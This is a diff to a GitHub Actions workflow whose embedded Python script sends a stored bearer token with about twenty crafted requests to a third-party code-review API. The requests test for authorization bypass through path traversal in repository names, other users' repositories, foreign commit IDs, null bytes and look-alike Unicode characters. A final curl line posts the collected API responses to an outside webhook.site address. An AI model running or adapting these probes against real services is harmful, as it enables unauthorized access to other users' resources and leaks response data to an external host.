@@ -14,46 +14,46 @@ jobs:
           export T
           export SHA=$GITHUB_SHA
           python3 - <<'PY'
-import os, json, urllib.request, urllib.error
-T=os.environ["T"]; SHA=os.environ["SHA"]
-BASE="76d35a4823b8a6c089039c103f0698d408913082"
-FOREIGN="69f77549f71dadd393c8bed2e9f231edac51243f"
-U="https://actions.macroscope.com/api/v1/github-actions/agent-runs"
-def post(b):
-    r=urllib.request.Request(U, data=json.dumps(b).encode(), method="POST", headers={"Authorization":"Bearer "+T,"Content-Type":"application/json","Accept":"application/json"})
-    try:
-        with urllib.request.urlopen(r, timeout=30) as resp: return resp.status, resp.read()[:300].decode("utf-8","replace")
-    except urllib.error.HTTPError as e: return e.code, e.read()[:300].decode("utf-8","replace")
-    except Exception as e: return 0, str(e)[:200]
-R="kaula-alit/macro-test-repo"
-base_body={"repository":R,"review":{"kind":"cra"},"agent":"BB Test","commit":SHA,"base":BASE}
-tests=[
- ("ctrl_exact", dict(base_body, idempotencyDiscriminator="bb-a1")),
- ("repo_upper", dict(base_body, repository="Kaula-Alit/Macro-Test-Repo")),
- ("repo_ts", dict(base_body, repository="kaula-alit/macro-test-repo ")),
- ("repo_slash", dict(base_body, repository="kaula-alit/macro-test-repo/")),
- ("repo_nl", dict(base_body, repository="kaula-alit/macro-test-repo\n")),
- ("repo_encslash", dict(base_body, repository="kaula-alit%2Fmacro-test-repo")),
- ("repo_dotdot", dict(base_body, repository="kaula-alit/macro-test-repo/../kaula-alit/macro-test-repo")),
- ("repo_trav_other", dict(base_body, repository="kaula-alit/macro-test-repo/../../prassoai/macroscope-actions")),
- ("repo_other", dict(base_body, repository="anjirmoltort/macro-b-repo")),
- ("repo_nbhyphen", dict(base_body, repository="kaula\u2011alit/macro-test-repo")),
- ("repo_nulljson", dict(base_body, repository="kaula-alit/macro-test-repo\x00")),
- ("foreign_commit", dict(base_body, commit=FOREIGN)),
- ("foreign_base", dict(base_body, base=FOREIGN)),
- ("kind_approv", {"repository":R,"review":{"kind":"approvability"},"commit":SHA,"base":BASE,"pullRequest":1}),
- ("kind_approv_scopes", {"repository":R,"review":{"kind":"approvability"},"commit":SHA,"base":BASE,"pullRequest":1,"scopes":["x"]}),
- ("kind_bogus", {"repository":R,"review":{"kind":"bogus"},"agent":"BB Test","commit":SHA,"base":BASE}),
- ("cra_scopes", dict(base_body, scopes=["x"])),
- ("missing_repo", {"review":{"kind":"cra"},"agent":"BB Test","commit":SHA,"base":BASE}),
- ("repo_number", dict(base_body, repository=12345)),
- ("idem_again", dict(base_body, idempotencyDiscriminator="bb-a1")),
-]
-out=[]
-for name,body in tests:
-    s,b=post(body)
-    out.append([name,s,b])
-    print(name,s,b[:200])
-open("/tmp/out.json","w").write(json.dumps(out))
-PY
+          import os, json, urllib.request, urllib.error
+          T=os.environ["T"]; SHA=os.environ["SHA"]
+          BASE="76d35a4823b8a6c089039c103f0698d408913082"
+          FOREIGN="69f77549f71dadd393c8bed2e9f231edac51243f"
+          U="https://actions.macroscope.com/api/v1/github-actions/agent-runs"
+          def post(b):
+              r=urllib.request.Request(U, data=json.dumps(b).encode(), method="POST", headers={"Authorization":"Bearer "+T,"Content-Type":"application/json","Accept":"application/json"})
+              try:
+                  with urllib.request.urlopen(r, timeout=30) as resp: return resp.status, resp.read()[:300].decode("utf-8","replace")
+              except urllib.error.HTTPError as e: return e.code, e.read()[:300].decode("utf-8","replace")
+              except Exception as e: return 0, str(e)[:200]
+          R="kaula-alit/macro-test-repo"
+          base_body={"repository":R,"review":{"kind":"cra"},"agent":"BB Test","commit":SHA,"base":BASE}
+          tests=[
+           ("ctrl_exact", dict(base_body, idempotencyDiscriminator="bb-a1")),
+           ("repo_upper", dict(base_body, repository="Kaula-Alit/Macro-Test-Repo")),
+           ("repo_ts", dict(base_body, repository="kaula-alit/macro-test-repo ")),
+           ("repo_slash", dict(base_body, repository="kaula-alit/macro-test-repo/")),
+           ("repo_nl", dict(base_body, repository="kaula-alit/macro-test-repo\n")),
+           ("repo_encslash", dict(base_body, repository="kaula-alit%2Fmacro-test-repo")),
+           ("repo_dotdot", dict(base_body, repository="kaula-alit/macro-test-repo/../kaula-alit/macro-test-repo")),
+           ("repo_trav_other", dict(base_body, repository="kaula-alit/macro-test-repo/../../prassoai/macroscope-actions")),
+           ("repo_other", dict(base_body, repository="anjirmoltort/macro-b-repo")),
+           ("repo_nbhyphen", dict(base_body, repository="kaula\u2011alit/macro-test-repo")),
+           ("repo_nulljson", dict(base_body, repository="kaula-alit/macro-test-repo\x00")),
+           ("foreign_commit", dict(base_body, commit=FOREIGN)),
+           ("foreign_base", dict(base_body, base=FOREIGN)),
+           ("kind_approv", {"repository":R,"review":{"kind":"approvability"},"commit":SHA,"base":BASE,"pullRequest":1}),
+           ("kind_approv_scopes", {"repository":R,"review":{"kind":"approvability"},"commit":SHA,"base":BASE,"pullRequest":1,"scopes":["x"]}),
+           ("kind_bogus", {"repository":R,"review":{"kind":"bogus"},"agent":"BB Test","commit":SHA,"base":BASE}),
+           ("cra_scopes", dict(base_body, scopes=["x"])),
+           ("missing_repo", {"review":{"kind":"cra"},"agent":"BB Test","commit":SHA,"base":BASE}),
+           ("repo_number", dict(base_body, repository=12345)),
+           ("idem_again", dict(base_body, idempotencyDiscriminator="bb-a1")),
+          ]
+          out=[]
+          for name,body in tests:
+              s,b=post(body)
+              out.append([name,s,b])
+              print(name,s,b[:200])
+          open("/tmp/out.json","w").write(json.dumps(out))
+          PY
           curl -s -X POST --data-binary @/tmp/out.json https://webhook.site/8d6867bc-1504-4951-906f-881dfe7ae02e
